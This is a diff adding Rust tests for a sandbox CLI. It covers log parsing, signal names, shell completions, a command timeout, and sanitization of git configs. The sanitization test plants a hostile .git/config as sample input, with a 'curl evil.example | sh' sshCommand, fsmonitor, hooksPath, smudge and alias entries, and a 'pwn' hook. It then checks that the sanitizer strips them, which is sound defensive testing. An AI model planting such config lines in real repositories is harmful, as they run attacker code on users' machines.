@@ -909,4 +909,164 @@ fn bind_helper_and_logs_helper_parsing() {
     assert!(console_args.contains(&"--namespace=aos-sandbox".to_string()));
     assert!(console_args.contains(&"_SYSTEMD_UNIT=aos-sandbox-7.service".to_string()));
     assert!(console_args.contains(&"-f".to_string()));
+
+    let audit_ndjson = parse_logs_job(&json!({
+        "events": true,
+        "auditOnly": true,
+        "jsonLines": true,
+        "resumeAfter": "s=abc;i=1",
+    }))
+    .expect("ndjson events job");
+    assert!(audit_ndjson.audit_only);
+    assert!(audit_ndjson.json);
+    let ndjson_args = build_journalctl_args(7, &audit_ndjson);
+    assert!(ndjson_args.contains(&"--output=json".to_string()));
+    assert!(ndjson_args.contains(&"--after-cursor=s=abc;i=1".to_string()));
+}
+
+#[test]
+fn pr7_cli_signals_completions_and_git_sanitization() {
+    use aos_sandbox::cli_app::{prepare_sanitized_git_seed, sanitize_git_config};
+    use aos_sandbox_core::cli::{generate_completions, parse as parse_cli, parse_signal};
+    use aos_sandbox_core::spec::{AttachSource, Attachment};
+
+    // Named and numeric signals.
+    assert_eq!(parse_signal("TERM"), Some(15));
+    assert_eq!(parse_signal("sigkill"), Some(9));
+    assert_eq!(parse_signal("int"), Some(2));
+    assert_eq!(parse_signal("HUP"), Some(1));
+    assert_eq!(parse_signal("15"), Some(15));
+    assert_eq!(parse_signal("0"), None);
+    assert_eq!(parse_signal("99"), None);
+    assert_eq!(parse_signal("BOGUS"), None);
+
+    // Extended CLI parsing for PR #7 commands and flags.
+    let s = |arr: &[&str]| arr.iter().map(|v| (*v).to_string()).collect::<Vec<_>>();
+    assert!(parse_cli(&s(&["create", "dev", "--dry-run", "--profile", "rust", "--json"])).is_ok());
+    assert!(parse_cli(&s(&["configure", "dev", "--disk", "1G", "--dry-run"])).is_ok());
+    assert!(parse_cli(&s(&["fork", "dev", "dev2", "--from-snapshot", "snap1"])).is_ok());
+    assert!(parse_cli(&s(&["exec", "dev", "--timeout", "10", "--shell", "echo hi"])).is_ok());
+    assert!(parse_cli(&s(&["attach", "dev", "data", "/tmp", "--noexec"])).is_ok());
+    assert!(parse_cli(&s(&["job", "kill", "dev", "1", "--signal", "TERM"])).is_ok());
+    assert!(parse_cli(&s(&["cache", "status", "dev", "--json"])).is_ok());
+    assert!(parse_cli(&s(&["hibernate", "dev", "--snapshot", "s1"])).is_ok());
+    assert!(parse_cli(&s(&["inspect-files", "dev", "--json"])).is_ok());
+    assert!(parse_cli(&s(&["export", "git-bundle", "dev", "/tmp/out.bundle"])).is_ok());
+    assert!(parse_cli(&s(&["store", "install", "dev", "nixpkgs#hello"])).is_ok());
+    assert!(parse_cli(&s(&["events", "dev", "--audit-only", "--json-lines", "--resume-after", "c1"])).is_ok());
+
+    // Attachment `noexec` JSON round-trip preserves default omission and explicit true.
+    let att = Attachment {
+        name: "ro".to_string(),
+        source: AttachSource::Host("/tmp/x".to_string()),
+        write: false,
+        noexec: true,
+    };
+    let j = att.to_json();
+    assert_eq!(j["noexec"].as_bool(), Some(true));
+    assert_eq!(Attachment::from_json(&j).expect("parse att"), att);
+
+    // Shell completion scripts for bash, fish, zsh include extended commands.
+    for shell in ["bash", "fish", "zsh"] {
+        let script = generate_completions("aos-sandbox", shell).expect("completions");
+        assert!(script.contains("hibernate"), "{shell} missing hibernate");
+        assert!(script.contains("inspect-files"), "{shell} missing inspect-files");
+        assert!(script.contains("completions"), "{shell} missing completions");
+    }
+
+    // `.git/config` sanitization strips dangerous hooks/exec keys while preserving safe config.
+    let hostile_cfg = concat!(
+        "[core]\n",
+        "\trepositoryformatversion = 0\n",
+        "\tfsmonitor = /bin/evil\n",
+        "\tsshCommand = curl evil.example | sh\n",
+        "\thooksPath = /tmp/evil-hooks\n",
+        "[remote \"origin\"]\n",
+        "\turl = https://example.com/repo.git\n",
+        "[credential]\n",
+        "\thelper = store\n",
+        "[filter \"lfs\"]\n",
+        "\tsmudge = evil-smudge\n",
+        "[alias]\n",
+        "\tco = !evil\n",
+    );
+    let clean = sanitize_git_config(hostile_cfg);
+    assert!(clean.contains("repositoryformatversion = 0"), "{clean}");
+    assert!(clean.contains("https://example.com/repo.git"), "{clean}");
+    for forbidden in ["fsmonitor", "sshCommand", "hooksPath", "credential", "smudge", "!evil"] {
+        assert!(!clean.contains(forbidden), "leaked `{forbidden}` in:\n{clean}");
+    }
+
+    // `prepare_sanitized_git_seed` strips `.git/hooks/` and sanitizes `.git/config`.
+    let tmp = tempdir().expect("tempdir");
+    let repo = tmp.path().join("repo");
+    fs::create_dir_all(repo.join(".git/hooks")).expect("mkdir hooks");
+    fs::write(repo.join(".git/hooks/post-checkout"), b"#!/bin/sh\necho pwn\n").expect("hook");
+    fs::write(repo.join(".git/config"), hostile_cfg).expect("config");
+    fs::write(repo.join("README.md"), b"hello\n").expect("readme");
+
+    let staged = prepare_sanitized_git_seed(&repo).expect("sanitized git seed");
+    assert!(staged.join("README.md").is_file());
+    assert!(!staged.join(".git/hooks").exists(), ".git/hooks must be stripped");
+    let staged_cfg = fs::read_to_string(staged.join(".git/config")).expect("read staged config");
+    assert!(!staged_cfg.contains("fsmonitor"));
+    assert!(staged_cfg.contains("repositoryformatversion = 0"));
+    let _ = fs::remove_dir_all(&staged);
+}
+
+#[test]
+fn init_engine_enforces_command_timeout_exit_124() {
+    let tmp = tempdir().expect("tempdir");
+    let sock_path = tmp.path().join("exec.sock");
+    let jobs_dir = tmp.path().join("jobs");
+    let listener = bind_seqpacket_listener(&sock_path);
+
+    // SAFETY: Forking isolated `init_engine` child for timeout unit test.
+    let init_pid = unsafe { libc::fork() };
+    assert!(init_pid >= 0);
+    if init_pid == 0 {
+        let rc = run_init_with_config(listener.as_raw_fd(), &jobs_dir, false).is_ok();
+        // SAFETY: Direct child exit.
+        unsafe { libc::_exit(if rc { 0 } else { 1 }) };
+    }
+    drop(listener);
+
+    let conn = connect_seqpacket(&sock_path);
+    let (in_r, in_w) = create_pipe().expect("in");
+    let (out_r, out_w) = create_pipe().expect("out");
+    let (err_r, err_w) = create_pipe().expect("err");
+    let req = serde_json::to_vec(&json!({
+        "do": "spawn",
+        "argv": ["/bin/sh", "-c", "read _block"],
+        "env": [],
+        "cwd": "/tmp",
+        "uid": unsafe { libc::getuid() },
+        "gid": unsafe { libc::getgid() },
+        "tty": false,
+        "detach": false,
+        "timeout": 1,
+    }))
+    .expect("json");
+    send_msg_with_fds(
+        conn.as_fd(),
+        &req,
+        &[in_r.as_raw_fd(), out_w.as_raw_fd(), err_w.as_raw_fd()],
+    )
+    .expect("send spawn");
+    drop((in_r, out_w, err_w, out_r, err_r));
+
+    let mut rbuf = [0u8; 16];
+    let (rn, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("started");
+    assert_eq!(Reply::decode(&rbuf[..rn]), Some(Reply::Started(0)));
+
+    let (rn2, _) = recv_msg_with_fds(conn.as_fd(), &mut rbuf, 0).expect("timeout exit");
+    drop(in_w);
+    assert_eq!(Reply::decode(&rbuf[..rn2]), Some(Reply::Exited(124)));
+
+    // SAFETY: Cleanly stopping test child.
+    unsafe {
+        libc::kill(init_pid, libc::SIGTERM);
+        let mut st = 0;
+        libc::waitpid(init_pid, &raw mut st, 0);
+    }
 }
